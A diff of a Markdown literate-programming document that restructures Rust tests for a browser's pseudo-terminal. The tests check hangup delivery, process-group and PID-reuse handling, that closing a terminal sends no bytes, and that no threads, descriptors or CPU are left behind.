+a pipeline whose group leader exits while the job keeps the foreground, and
+returns the group's id once no process has it. Its controls: the terminal
+and the shell both report that group as the foreground one, it isn't the
+shell's, the shell ignores hangup, and the group has no members.
+
+```rust
+fn leave_the_foreground_group_empty(pty: &Pty, rx: &mpsc::Receiver<Vec<u8>>, shell: i32) -> i32 {
+    // A shell that ignores hangup passes none on to its jobs, so only the
+    // `Pty` itself can signal the group.
+    pty.write(b"trap '' HUP; printf 'TR%s\\n' -SET\n").unwrap();
+    let _ = collect(rx, "TR-SET");
+    // A pipeline: `true` leads the job's group and exits; perl leaves the
+    // group for one of its own and keeps the job running, so the shell
+    // doesn't take the foreground back and the group is left empty.
+    pty.write(
+        b"true | perl -e '$g = getpgrp(); setpgrp(0, 0); printf(qq(DG%s=%d;MV=%d;OWN=%d;END%s\\n), q(-ID), $g, $$, getpgrp(), q(X)); sleep 30'\n",
+    )
+    .unwrap();
+    let out = collect(rx, "ENDX");
+    let group = marker(&out, "DG-ID");
+    let moved = marker(&out, "MV");
+    // Wait for the shell to reap `true`, so the ID is free.
+    let deadline = Instant::now() + Duration::from_secs(5);
+    while std::path::Path::new(&format!("/proc/{group}")).exists() && Instant::now() < deadline {
+        std::thread::sleep(Duration::from_millis(20));
+    }
+    std::thread::sleep(Duration::from_millis(200));
+
+    // Controls: the terminal's foreground group is `group`, as the `Pty`
+    // reads it, and it has no members (no process has the ID, and the
+    // group can't be signalled).
+    let reported = pty.master.process_group_leader();
+    assert_eq!(reported, Some(group), "control: tcgetpgrp on the master reports the job's group");
+    assert_eq!(foreground_group(shell), group, "control: the shell's tpgid is the job's group");
+    assert_ne!(group, pgrp(shell), "control: the job's group isn't the shell's");
+    assert!(ignores_hangup(shell), "control: the shell ignores hangup");
+    assert!(!std::path::Path::new(&format!("/proc/{group}")).exists(), "control: no process has PID {group}");
+    let probe = unsafe { libc::kill(-group, 0) };
+    assert_eq!(
+        (probe, std::io::Error::last_os_error().raw_os_error()),
+        (-1, Some(libc::ESRCH)),
+        "control: group {group} has no members"
+    );
+    assert_eq!(pgrp(moved), moved, "control: perl left the group for its own");
+    assert_eq!(session(moved), shell, "control: perl stays in the terminal's session");
+    group
+}
+```
+
+`start_unrelated_with_pid` starts the recorder, in a session of its own,
+with the PID `want`. It writes to `/proc/sys/kernel/ns_last_pid` (root
+only) and retries, up to 50 times, while something else takes the PID
+first. It returns the child, or why it couldn't, and the attempts made.
+
+```rust
 fn start_unrelated_with_pid(
     want: i32,
     script: &std::path::Path,
@@ -1121,86 +1417,23 @@ fn start_unrelated_with_pid(
     }
     (Err(format!("PID {want} was taken by something else in each of {ATTEMPTS} attempts")), ATTEMPTS)
 }
+```
 
-#[test]
-fn dropping_signals_no_unrelated_process_that_reuses_a_dead_foreground_groups_id() {
-    // The reviewer's finding: once every member of the terminal's
-    // foreground group has gone, the terminal still reports that group's
-    // ID, and an unrelated process may later hold it as its PID, session
-    // and group. Closing the terminal must not signal it.
-    if unsafe { libc::geteuid() } != 0 {
-        eprintln!("\n*** SKIPPED dropping_signals_no_unrelated_process_that_reuses_a_dead_foreground_groups_id: not root, so the PID can't be chosen (needs /proc/sys/kernel/ns_last_pid). NOTHING WAS CHECKED. ***\n");
-        return;
-    }
-    let (pty, rx, shell) = interactive_shell();
-    // A shell that ignores hangup passes none on to its jobs, so only the
-    // `Pty` itself can signal the group.
-    pty.write(b"trap '' HUP; printf 'TR%s\\n' -SET\n").unwrap();
-    let _ = collect(&rx, "TR-SET");
-    // A pipeline: `true` leads the job's group and exits; perl leaves the
-    // group for one of its own and keeps the job running, so the shell
-    // doesn't take the foreground back and the group is left empty.
-    pty.write(
-        b"true | perl -e '$g = getpgrp(); setpgrp(0, 0); printf(qq(DG%s=%d;MV=%d;OWN=%d;END%s\\n), q(-ID), $g, $$, getpgrp(), q(X)); sleep 30'\n",
-    )
-    .unwrap();
-    let out = collect(&rx, "ENDX");
-    let group = marker(&out, "DG-ID");
-    let moved = marker(&out, "MV");
-    // Wait for the shell to reap `true`, so the ID is free.
-    let deadline = Instant::now() + Duration::from_secs(5);
-    while std::path::Path::new(&format!("/proc/{group}")).exists() && Instant::now() < deadline {
-        std::thread::sleep(Duration::from_millis(20));
-    }
-    std::thread::sleep(Duration::from_millis(200));
+`check_the_unrelated_program` checks the recorder before the close: it has
+its handler in place, holds the dead group's id as PID, session and group,
+is outside the terminal's session and the browser's group, catches hangup
+rather than ignoring it, and the terminal still reports the same group. On
+a failed control, the recorder is killed before the panic; the terminal's
+session is cleaned up as the `Pty` drops.
 
-    // Controls: the terminal's foreground group is `group`, as the `Pty`
-    // reads it, and it has no members (no process has the ID, and the
-    // group can't be signalled).
-    let reported = pty.master.process_group_leader();
-    assert_eq!(reported, Some(group), "control: tcgetpgrp on the master reports the job's group");
-    assert_eq!(foreground_group(shell), group, "control: the shell's tpgid is the job's group");
-    assert_ne!(group, pgrp(shell), "control: the job's group isn't the shell's");
-    assert!(ignores_hangup(shell), "control: the shell ignores hangup");
-    assert!(!std::path::Path::new(&format!("/proc/{group}")).exists(), "control: no process has PID {group}");
-    let probe = unsafe { libc::kill(-group, 0) };
-    assert_eq!(
-        (probe, std::io::Error::last_os_error().raw_os_error()),
-        (-1, Some(libc::ESRCH)),
-        "control: group {group} has no members"
-    );
-    assert_eq!(pgrp(moved), moved, "control: perl left the group for its own");
-    assert_eq!(session(moved), shell, "control: perl stays in the terminal's session");
-
-    // An unrelated program takes the ID as its PID, session and group.
-    let script = temp("hangup-recorder.py");
-    std::fs::write(&script, HANGUP_RECORDER).unwrap();
-    let rec = temp("hangup-record");
-    let (started, attempts) = start_unrelated_with_pid(group, &script, &rec);
-    let mut unrelated = match started {
-        Ok(child) => {
-            eprintln!("dead-group reuse: PID {group} obtained on attempt {attempts}");
-            child
-        }
-        Err(why) => {
-            close(pty, shell, &[], &[]);
-            let _ = std::fs::remove_file(&script);
-            eprintln!("\n*** SKIPPED dropping_signals_no_unrelated_process_that_reuses_a_dead_foreground_groups_id: {why} (after {attempts} attempt(s)). NOTHING WAS CHECKED. ***\n");
-            return;
-        }
-    };
-    let ready = wait_for_text(&rec, &["ready"], 5);
-    // Controls: it holds the ID as PID, session and group, is outside the
-    // terminal's session and the browser's group, catches hangup rather
-    // than ignoring it, and the terminal still reports the same group.
-    let pid = unrelated.id() as i32;
+```rust
+fn check_the_unrelated_program(pty: &Pty, pid: i32, group: i32, shell: i32, rec: &std::path::Path) {
+    let ready = wait_for_text(rec, &["ready"], 5);
     let ok_ready = ready.lines().any(|l| l == "ready");
     let s = stat(pid);
     let catches = catches_hangup(pid);
     let ignores = ignores_hangup(pid);
     let still = pty.master.process_group_leader();
-    // On a failed control, the unrelated program is killed before the
-    // panic; the terminal's session is cleaned up as the `Pty` drops.
     let check = |cond: bool, what: &str| {
         if !cond {
             unsafe { libc::kill(pid, libc::SIGKILL) };
@@ -1214,72 +1447,48 @@ fn dropping_signals_no_unrelated_process_that_reuses_a_dead_foreground_groups_id
     check(group != unsafe { libc::getpgrp() }, "it isn't in the browser's group");
     check(catches && !ignores, "it catches hangup and doesn't ignore it");
     check(still == Some(group), "the terminal still reports the dead group as foreground");
-
-    // Close the terminal; `close` waits `KEEPS_RUNNING_FOR` (1.5 s).
-    let closed = close(pty, shell, &[], &[]);
-    let got = std::fs::read_to_string(&rec).unwrap_or_default();
-    let hangups: Vec<&str> = got.lines().filter(|l| l.starts_with("HUP")).collect();
-
-    // Control: it records a hangup sent to it directly.
-    let before = got.lines().count();
-    unsafe { libc::kill(pid, libc::SIGHUP) };
-    let deadline = Instant::now() + Duration::from_secs(3);
-    let mut records = false;
-    while Instant::now() < deadline {
-        let now = std::fs::read_to_string(&rec).unwrap_or_default();
-        if now.lines().skip(before).any(|l| l.starts_with("HUP")) {
-            records = true;
-            break;
-        }
-        std::thread::sleep(Duration::from_millis(50));
-    }
-    let _ = unrelated.kill();
-    let _ = unrelated.wait();
-    let _ = std::fs::remove_file(&script);
-    let _ = std::fs::remove_file(&rec);
-
-    assert!(closed.took < Duration::from_millis(50), "dropping waited {:?}", closed.took);
-    assert!(records, "control: the unrelated program records a hangup sent to it");
-    assert!(
-        hangups.is_empty(),
-        "closing the terminal signalled an unrelated process {pid} (outside the session {shell}) that reused the dead foreground group's ID: {hangups:?}"
-    );
 }
 ```
 
-#### Closing types nothing
+`catches_hangup` reads the process's caught-signal mask.
+
+```rust
+fn catches_hangup(pid: i32) -> bool {
+    let status = std::fs::read_to_string(format!("/proc/{pid}/status")).expect("running");
+    let mask = status.lines().find_map(|l| l.strip_prefix("SigCgt:")).expect("SigCgt");
+    u64::from_str_radix(mask.trim(), 16).unwrap() & 1 << (libc::SIGHUP - 1) != 0
+}
+```
+
+`records_a_hangup_sent_to_it` is the control that the recorder works after
+the close: it sends the recorder a hangup directly and waits up to 3 s for
+a new `HUP` line after the first `before` lines of its record.
+
+```rust
+fn records_a_hangup_sent_to_it(pid: i32, rec: &std::path::Path, before: usize) -> bool {
+    unsafe { libc::kill(pid, libc::SIGHUP) };
+    let deadline = Instant::now() + Duration::from_secs(3);
+    while Instant::now() < deadline {
+        let now = std::fs::read_to_string(rec).unwrap_or_default();
+        if now.lines().skip(before).any(|l| l.starts_with("HUP")) {
+            return true;
+        }
+        std::thread::sleep(Duration::from_millis(50));
+    }
+    false
+}
+```
+
+##### Closing types nothing
 
 Closing never types into the terminal (D53): no newline, no end-of-input
 character, nothing. A program reading from it sees the terminal closed (end
 of file or an error), or keeps waiting; it never receives a line or a byte.
 
-`temp` gives a unique path in the temporary folder for this test run, and
-`wait_for_text` waits up to `secs` seconds for a file to contain any of
-`what`, returning its text either way.
-```rust
-fn temp(tag: &str) -> std::path::PathBuf {
-    static N: std::sync::atomic::AtomicUsize = std::sync::atomic::AtomicUsize::new(0);
-    let n = N.fetch_add(1, std::sync::atomic::Ordering::Relaxed);
-    let p = std::env::temp_dir().join(format!("pty-test-{tag}-{}-{n}", std::process::id()));
-    let _ = std::fs::remove_file(&p);
-    p
-}
-
-fn wait_for_text(path: &std::path::Path, what: &[&str], secs: u64) -> String {
-    let deadline = Instant::now() + Duration::from_secs(secs);
-    loop {
-        let text = std::fs::read_to_string(path).unwrap_or_default();
-        if what.iter().any(|w| text.contains(w)) || Instant::now() >= deadline {
-            return text;
-        }
-        std::thread::sleep(Duration::from_millis(50));
-    }
-}
-```
-
 A foreground `sh` that ignores hangup and waits in `read` gets no line when
 the terminal closes; a first read is the control that a typed line does
-reach it.
+reach it. This fails if closing types a newline or end-of-input into the
+terminal, as portable-pty's own writer does when dropped.
 
 ```rust
 #[test]
@@ -1326,10 +1535,7 @@ fn dropping_types_no_line_into_a_reading_program() {
 `RECORDER` is a Python program that puts the terminal in raw mode, so every
 byte arrives as it is sent (an end-of-input character too), records every
 read until one returns end-of-file or an error, and then waits; it ignores
-hangup. `record_reads_across_close` runs it as the terminal's only program,
-types "ab" as a control, closes the terminal, and returns what it read in the
-2 s after the close. Two tests use that: closing sends no bytes, and the
-recorder's next read returns end-of-file or an error rather than blocking.
+hangup.
 
 ```rust
 const RECORDER: &str = r#"
@@ -1353,7 +1559,13 @@ while True:
     rec.write("data:%s\n" % b.hex())
 time.sleep(30)
 "#;
+```
 
+`record_reads_across_close` runs `RECORDER` as the terminal's only program,
+types "ab" as a control, closes the terminal, and returns what it read in
+the 2 s after the close, with how long the drop took.
+
+```rust
 fn record_reads_across_close() -> (Vec<String>, Duration) {
     let script = temp("recorder.py");
     std::fs::write(&script, RECORDER).unwrap();
@@ -1378,7 +1590,13 @@ fn record_reads_across_close() -> (Vec<String>, Duration) {
     let _ = std::fs::remove_file(&rec);
     (after.lines().skip(control_lines).map(str::to_string).collect(), closed.took)
 }
+```
 
+Closing sends no bytes, not even in raw mode, where an end-of-input
+character would arrive as a byte. This fails if closing writes anything to
+the master.
+
+```rust
 #[test]
 fn dropping_sends_no_bytes_into_the_terminal() {
     let (after, took) = record_reads_across_close();
@@ -1386,7 +1604,13 @@ fn dropping_sends_no_bytes_into_the_terminal() {
     let typed: Vec<&String> = after.iter().filter(|l| l.starts_with("data:")).collect();
     assert!(typed.is_empty(), "closing sent bytes into the terminal (hex): {typed:?}; whole record after the close: {after:?}");
 }
+```
 
+After the close, the recorder's next read returns end-of-file or an error
+rather than blocking. This fails if the browser keeps a handle on the master
+open, so the terminal never hangs up.
+
+```rust
 #[test]
 fn after_dropping_a_survivors_read_sees_the_terminal_closed() {
     // D53: a program that keeps running sees a closed terminal; its read
@@ -1403,10 +1627,7 @@ fn after_dropping_a_survivors_read_sees_the_terminal_closed() {
 `foreground_job` starts a command line as a foreground job of an interactive
 bash, which ignores hangup or not, and checks its controls: the job runs in
 the session, in the foreground, as a job of its own, doesn't ignore hangup,
-and leads its group or not, as asked. With it: a pipeline whose group leader
-has exited ends through the shell passing on hangup; and the foreground
-program of a shell that ignores hangup keeps running, and sees the terminal
-closed (its waiting read returns end-of-file or an error, and a write fails).
+and leads its group or not, as asked.
 
 ```rust
 fn foreground_job(
@@ -1443,7 +1664,13 @@ fn foreground_job(
     }
     (pty, rx, shell, fg)
 }
+```
 
+A pipeline whose group leader has exited still ends, through the shell
+passing on hangup to the job's group. This fails if the hangup doesn't reach
+a group whose leader is gone.
+
+```rust
 #[test]
 fn dropping_ends_a_pipeline_whose_group_leader_has_exited_through_the_shell_passing_on_hangup() {
     // The shell doesn't ignore hangup, so it passes the hangup on to the
@@ -1457,7 +1684,14 @@ fn dropping_ends_a_pipeline_whose_group_leader_has_exited_through_the_shell_pass
     close(pty, shell, &[shell, fg], &[])
         .assert(&format!("pipeline program {fg}, whose group leader had exited, of a shell not ignoring hangup"));
 }
+```
 
+The foreground program of a shell that ignores hangup keeps running, and
+sees the terminal closed: its waiting read returns end-of-file or an error,
+and a write fails. This fails if closing signals the foreground job itself,
+or leaves the terminal open.
+
+```rust
 #[test]
 fn dropping_leaves_the_foreground_program_of_a_shell_that_ignores_hangup_running_on_a_closed_terminal() {
     // The shell ignores hangup, so it passes none on, and the browser
@@ -1498,129 +1732,51 @@ fn dropping_leaves_the_foreground_program_of_a_shell_that_ignores_hangup_running
 }
 ```
 
-#### Nothing left behind
+##### Nothing left behind
 
 After closing, the browser holds no thread, no file handle and no CPU on
 behalf of the terminal (D53), even while a detached program from it keeps
 running; that program's writes to the terminal fail.
 
-Threads, descriptors and CPU time are counted for the whole process
-(`threads_and_fds` and `cpu_ticks` read `/proc/self`), so the test re-runs
-itself, alone, in a child process of the test binary, where no other test's
-threads run. It finds itself by its own name, built from `module_path!()`
-without the crate's name (`viewer::tests::…`), so the name must stay as it is.
-`Survivors` kills the detached programs, and anything left in their sessions,
-however the test ends.
+Threads, descriptors and CPU time are counted for the whole process, so the
+test re-runs itself, alone, in a child process of the test binary, where no
+other test's threads run. It finds itself by its own name, built from
+`module_path!()` without the crate's name (`viewer::tests::…`), so the name
+must stay as it is.
+
+The test reads as its steps: a warm-up gives the baseline, `CYCLES`
+terminals are opened and closed, each leaving a detached survivor, and then
+the counts, the idle CPU and the survivors' writes are judged. It fails if
+threads or descriptors grow with the closes, if a survivor's writes to its
+closed terminal still succeed, or if the process uses more than 0.1 s of CPU
+in 1.5 s with no terminal open.
+
 ```rust
-fn threads_and_fds() -> (usize, usize) {
-    let count = |d| std::fs::read_dir(d).map_or(0, |r| r.count());
-    (count("/proc/self/task"), count("/proc/self/fd"))
-}
-
-fn cpu_ticks() -> u64 {
-    let s = std::fs::read_to_string("/proc/self/stat").unwrap();
-    let f: Vec<&str> = s.rsplit_once(')').unwrap().1.split_whitespace().collect();
-    f[11].parse::<u64>().unwrap() + f[12].parse::<u64>().unwrap()
-}
-
-struct Survivors(Vec<(i32, i32)>);
-
-impl Drop for Survivors {
-    fn drop(&mut self) {
-        for &(pid, sid) in &self.0 {
-            unsafe { libc::kill(pid, libc::SIGKILL) };
-            for p in in_session(sid) {
-                unsafe { libc::kill(p, libc::SIGKILL) };
-            }
-        }
-    }
-}
-
 #[test]
 fn closing_terminals_leaves_no_threads_files_or_cpu_behind() {
     // Counts of threads, descriptors and CPU are per process, so this
     // runs alone in a child process of this test binary, where no other
     // test's threads run.
     const CHILD: &str = "PTY_TEST_RESOURCES_CHILD";
-    let name = format!("{}::closing_terminals_leaves_no_threads_files_or_cpu_behind", module_path!().split_once("::").unwrap().1);
     if std::env::var_os(CHILD).is_none() {
-        let out = std::process::Command::new(std::env::current_exe().unwrap())
-            .args([name.as_str(), "--exact", "--test-threads=1", "--nocapture"])
-            .env(CHILD, "1")
-            .output()
-            .unwrap();
-        let text = format!("{}{}", String::from_utf8_lossy(&out.stdout), String::from_utf8_lossy(&out.stderr));
-        // Control: the child ran exactly this test.
-        assert!(text.contains("1 passed") || text.contains("1 failed"), "the child didn't run the test: {text}");
-        assert!(out.status.success(), "in the child process:\n{text}");
+        let name = format!("{}::closing_terminals_leaves_no_threads_files_or_cpu_behind", module_path!().split_once("::").unwrap().1);
+        run_alone_in_a_child_process(&name, CHILD);
         return;
     }
 
-    const CYCLES: usize = 5;
-    // A warm-up terminal, so one-time set-up isn't counted.
-    let (pty, _rx, shell) = interactive_shell();
-    drop(Arc::try_unwrap(pty).ok().unwrap());
-    let deadline = Instant::now() + Duration::from_secs(3);
-    while !ended(shell) && Instant::now() < deadline {
-        std::thread::sleep(Duration::from_millis(50));
-    }
-    std::thread::sleep(Duration::from_millis(500));
-    let base = threads_and_fds();
-
+    let base = baseline_after_a_warm_up();
     let mut survivors = Survivors(Vec::new());
     let mut records = Vec::new();
     let mut after_each = Vec::new();
     for _ in 0..CYCLES {
-        let (pty, rx, shell) = interactive_shell();
-        let rec = temp("survivor");
-        // A disowned job that ignores hangup and writes to the terminal
-        // without pause, recording each write that fails.
-        let cmd = format!(
-            "bash -c 'trap \"\" HUP; printf \"SV%s=%s;END%s\\n\" -PID $$ X; \
-                 while :; do if ! printf \"%04096d\" 0 2>/dev/null; then echo write-failed >> {r}; sleep 1; fi; done' & disown\n",
-            r = rec.display()
-        );
-        pty.write(cmd.as_bytes()).unwrap();
-        let sv = marker(&collect(&rx, "ENDX"), "SV-PID");
-        survivors.0.push((sv, shell));
-        std::thread::sleep(Duration::from_millis(200));
-        // Controls: the survivor runs in this terminal's session, isn't
-        // in the shell's group, ignores hangup, and has written to the
-        // terminal (its marker arrived).
-        assert!(!ended(sv));
-        assert_eq!(session(sv), shell);
-        assert_ne!(pgrp(sv), pgrp(shell));
-        assert!(ignores_hangup(sv));
-        let pty = Arc::try_unwrap(pty).ok().expect("the only reference");
-        let start = Instant::now();
-        drop(pty);
-        let took = start.elapsed();
-        assert!(took < Duration::from_millis(50), "dropping waited {took:?}");
-        drop(rx);
-        // Control that the hangup was sent: the shell ends.
-        let deadline = Instant::now() + Duration::from_secs(3);
-        while !ended(shell) && Instant::now() < deadline {
-            std::thread::sleep(Duration::from_millis(50));
-        }
-        assert!(ended(shell), "control: the shell {shell} ends on close");
-        // Settle: up to 2 s for counts to return to the baseline.
-        let deadline = Instant::now() + Duration::from_secs(2);
-        let mut now = threads_and_fds();
-        while (now.0 > base.0 || now.1 > base.1) && Instant::now() < deadline {
-            std::thread::sleep(Duration::from_millis(100));
-            now = threads_and_fds();
-        }
+        let (now, rec) = close_a_terminal_leaving_a_survivor(base, &mut survivors);
         after_each.push(now);
         records.push(rec);
     }
     // Idle CPU, with every survivor still running.
     std::thread::sleep(Duration::from_millis(300));
     let alive: Vec<i32> = survivors.0.iter().map(|s| s.0).filter(|&p| !ended(p)).collect();
-    let t0 = cpu_ticks();
-    let w0 = Instant::now();
-    std::thread::sleep(Duration::from_millis(1500));
-    let ticks = cpu_ticks() - t0;
-    let idle = w0.elapsed();
+    let (ticks, idle) = cpu_ticks_while_idle();
     let per_sec = unsafe { libc::sysconf(libc::_SC_CLK_TCK) } as u64;
     let failed: Vec<String> = records.iter().map(|r| wait_for_text(r, &["write-failed"], 2)).collect();
     drop(survivors);
@@ -1631,6 +1787,131 @@ fn closing_terminals_leaves_no_threads_files_or_cpu_behind() {
     eprintln!("baseline (threads, fds) {base:?}; after each close {after_each:?}; idle CPU {ticks}/{per_sec} s over {idle:?}");
     // Control: the survivors kept running (they were detached).
     assert_eq!(alive.len(), CYCLES, "control: every survivor still runs at the measurement");
+    let problems = resource_problems(base, last, &after_each, &failed, ticks, per_sec, idle);
+    assert!(problems.is_empty(), "{}", problems.join("; "));
+}
+```
+
+Five terminals are opened and closed.
+
+```rust
+const CYCLES: usize = 5;
+```
+
+`run_alone_in_a_child_process` runs the test `name` in a child process of
+the test binary, with `child_var` set so the child does the work, and fails
+if the child fails. Its control is that the child ran exactly that one test.
+
+```rust
+fn run_alone_in_a_child_process(name: &str, child_var: &str) {
+    let out = std::process::Command::new(std::env::current_exe().unwrap())
+        .args([name, "--exact", "--test-threads=1", "--nocapture"])
+        .env(child_var, "1")
+        .output()
+        .unwrap();
+    let text = format!("{}{}", String::from_utf8_lossy(&out.stdout), String::from_utf8_lossy(&out.stderr));
+    // Control: the child ran exactly this test.
+    assert!(text.contains("1 passed") || text.contains("1 failed"), "the child didn't run the test: {text}");
+    assert!(out.status.success(), "in the child process:\n{text}");
+}
+```
+
+`baseline_after_a_warm_up` opens and closes one terminal, so one-time
+set-up isn't counted, waits for it to settle, and returns the counts of
+threads and descriptors.
+
+```rust
+fn baseline_after_a_warm_up() -> (usize, usize) {
+    let (pty, _rx, shell) = interactive_shell();
+    drop(Arc::try_unwrap(pty).ok().unwrap());
+    let deadline = Instant::now() + Duration::from_secs(3);
+    while !ended(shell) && Instant::now() < deadline {
+        std::thread::sleep(Duration::from_millis(50));
+    }
+    std::thread::sleep(Duration::from_millis(500));
+    threads_and_fds()
+}
+```
+
+`close_a_terminal_leaving_a_survivor` opens a terminal, starts in it a
+disowned job that ignores hangup and writes to the terminal without pause,
+recording each write that fails, and closes the terminal. The survivor is
+added to `survivors` as soon as it is known, so it is killed however the
+test ends. It returns the counts of threads and descriptors once they are
+back at `base` (or after 2 s), and the survivor's record.
+
+```rust
+fn close_a_terminal_leaving_a_survivor(base: (usize, usize), survivors: &mut Survivors) -> ((usize, usize), std::path::PathBuf) {
+    let (pty, rx, shell) = interactive_shell();
+    let rec = temp("survivor");
+    // A disowned job that ignores hangup and writes to the terminal
+    // without pause, recording each write that fails.
+    let cmd = format!(
+        "bash -c 'trap \"\" HUP; printf \"SV%s=%s;END%s\\n\" -PID $$ X; \
+             while :; do if ! printf \"%04096d\" 0 2>/dev/null; then echo write-failed >> {r}; sleep 1; fi; done' & disown\n",
+        r = rec.display()
+    );
+    pty.write(cmd.as_bytes()).unwrap();
+    let sv = marker(&collect(&rx, "ENDX"), "SV-PID");
+    survivors.0.push((sv, shell));
+    std::thread::sleep(Duration::from_millis(200));
+    // Controls: the survivor runs in this terminal's session, isn't
+    // in the shell's group, ignores hangup, and has written to the
+    // terminal (its marker arrived).
+    assert!(!ended(sv));
+    assert_eq!(session(sv), shell);
+    assert_ne!(pgrp(sv), pgrp(shell));
+    assert!(ignores_hangup(sv));
+    let pty = Arc::try_unwrap(pty).ok().expect("the only reference");
+    let start = Instant::now();
+    drop(pty);
+    let took = start.elapsed();
+    assert!(took < Duration::from_millis(50), "dropping waited {took:?}");
+    drop(rx);
+    // Control that the hangup was sent: the shell ends.
+    let deadline = Instant::now() + Duration::from_secs(3);
+    while !ended(shell) && Instant::now() < deadline {
+        std::thread::sleep(Duration::from_millis(50));
+    }
+    assert!(ended(shell), "control: the shell {shell} ends on close");
+    // Settle: up to 2 s for counts to return to the baseline.
+    let deadline = Instant::now() + Duration::from_secs(2);
+    let mut now = threads_and_fds();
+    while (now.0 > base.0 || now.1 > base.1) && Instant::now() < deadline {
+        std::thread::sleep(Duration::from_millis(100));
+        now = threads_and_fds();
+    }
+    (now, rec)
+}
+```
+
+`cpu_ticks_while_idle` measures the process's CPU ticks over 1.5 s, and
+how long the measurement took.
+
+```rust
+fn cpu_ticks_while_idle() -> (u64, Duration) {
+    let t0 = cpu_ticks();
+    let w0 = Instant::now();
+    std::thread::sleep(Duration::from_millis(1500));
+    (cpu_ticks() - t0, w0.elapsed())
+}
+```
+
+`resource_problems` judges the measurements: threads or descriptors that
+grew by a close's worth over the baseline, survivors whose writes to the
+closed terminal still succeed, and more than 0.1 s of CPU in 1.5 s while
+nothing is open.
+
+```rust
+fn resource_problems(
+    base: (usize, usize),
+    last: (usize, usize),
+    after_each: &[(usize, usize)],
+    failed: &[String],
+    ticks: u64,
+    per_sec: u64,
+    idle: Duration,
+) -> Vec<String> {
     let mut problems = Vec::new();
     if last.0 >= base.0 + CYCLES {
         problems.push(format!(
@@ -1654,16 +1935,53 @@ fn closing_terminals_leaves_no_threads_files_or_cpu_behind() {
     if ticks * 10 > per_sec {
         problems.push(format!("the process used {ticks}/{per_sec} s of CPU in {idle:?} with no terminal open"));
     }
-    assert!(problems.is_empty(), "{}", problems.join("; "));
+    problems
 }
 ```
 
-### The default shell, writes and flow control
+`threads_and_fds` counts this process's threads and open descriptors.
 
-The user's default shell starts and runs a command. A 200 KiB write to a
-program that isn't reading returns at once, since writing only queues. Output
-stops once `MAX_IN_FLIGHT` bytes (plus at most one 16 KiB read) are in flight,
-nothing more arrives until acknowledged, and more arrives after.
+```rust
+fn threads_and_fds() -> (usize, usize) {
+    let count = |d| std::fs::read_dir(d).map_or(0, |r| r.count());
+    (count("/proc/self/task"), count("/proc/self/fd"))
+}
+```
+
+`cpu_ticks` reads this process's user and system CPU time, in clock ticks.
+
+```rust
+fn cpu_ticks() -> u64 {
+    let s = std::fs::read_to_string("/proc/self/stat").unwrap();
+    let f: Vec<&str> = s.rsplit_once(')').unwrap().1.split_whitespace().collect();
+    f[11].parse::<u64>().unwrap() + f[12].parse::<u64>().unwrap()
+}
+```
+
+`Survivors` holds the detached programs with their sessions, and kills them,
+and anything left in their sessions, when it drops, however the test ends.
+
+```rust
+struct Survivors(Vec<(i32, i32)>);
+```
+
+```rust
+impl Drop for Survivors {
+    fn drop(&mut self) {
+        for &(pid, sid) in &self.0 {
+            unsafe { libc::kill(pid, libc::SIGKILL) };
+            for p in in_session(sid) {
+                unsafe { libc::kill(p, libc::SIGKILL) };
+            }
+        }
+    }
+}
+```
+
+#### The default shell, writes and flow control
+
+The user's default shell starts and runs a command. This fails if
+`shell_command` stops starting the default program when none is given.
 
 ```rust
 #[test]
@@ -1672,12 +1990,23 @@ fn the_default_shell_starts() {
     pty.write(b"echo default-$((1+1))\n").unwrap();
     assert!(collect(&rx, "default-2").contains("default-2"));
 }
+```
 
+`spawn_default` starts the user's default shell in an 80 by 24 terminal,
+sending its output to a channel.
+
+```rust
 fn spawn_default() -> (Pty, mpsc::Receiver<Vec<u8>>) {
     let (tx, rx) = mpsc::channel();
     (Pty::spawn(None, 80, 24, move |b| { let _ = tx.send(b); }, || {}).unwrap(), rx)
 }
+```
 
+A 200 KiB write to a program that isn't reading returns at once, since
+writing only queues. This fails if `write` writes to the terminal on the
+caller's thread.
+
+```rust
 #[test]
 fn a_large_write_to_a_program_not_reading_returns_at_once() {
     let (pty, _rx) = spawn(&["/bin/sh", "-c", "sleep 5"]);
@@ -1685,7 +2014,13 @@ fn a_large_write_to_a_program_not_reading_returns_at_once() {
     pty.write(&vec![b'a'; 200 * 1024]).unwrap();
     assert!(start.elapsed() < Duration::from_millis(100));
 }
+```
 
+Output stops once `MAX_IN_FLIGHT` bytes (plus at most one 16 KiB read) are
+in flight, nothing more arrives until acknowledged, and more arrives after.
+This fails if the reader doesn't pause, or doesn't wake on `ack`.
+
+```rust
 #[test]
 fn output_pauses_until_acknowledged() {
     let (tx, rx) = mpsc::channel::<Vec<u8>>();
